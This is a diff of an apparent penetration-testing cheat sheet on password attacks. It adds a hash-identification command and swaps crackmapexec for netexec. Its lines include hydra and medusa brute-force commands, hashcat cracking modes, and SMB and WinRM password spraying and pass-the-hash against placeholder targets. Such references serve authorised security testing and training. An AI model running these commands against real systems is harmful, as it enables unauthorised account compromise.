@@ -8,6 +8,7 @@
 # Identify hash type
 hash-identifier 'HASH'
 hashid 'HASH'
+nth --text 'HASH'
 
 # hashcat — mode reference
 hashcat -m 0     hashes.txt rockyou.txt   # MD5
@@ -37,10 +38,10 @@ hydra -l admin -P rockyou.txt TARGET ssh -t 4
 hydra -L users.txt -P rockyou.txt TARGET ftp
 hydra -l admin -P rockyou.txt TARGET rdp
 
-# crackmapexec password spray
-crackmapexec smb TARGET -u users.txt -p passwords.txt --continue-on-success
-crackmapexec smb TARGET -u admin -H NTLM_HASH
-crackmapexec winrm TARGET -u user -p pass
+# netexec password spray
+nxc smb TARGET -u users.txt -p passwords.txt --continue-on-success
+nxc smb TARGET -u admin -H NTLM_HASH
+nxc winrm TARGET -u user -p pass
 
 # medusa
 medusa -h TARGET -u admin -P rockyou.txt -M ssh
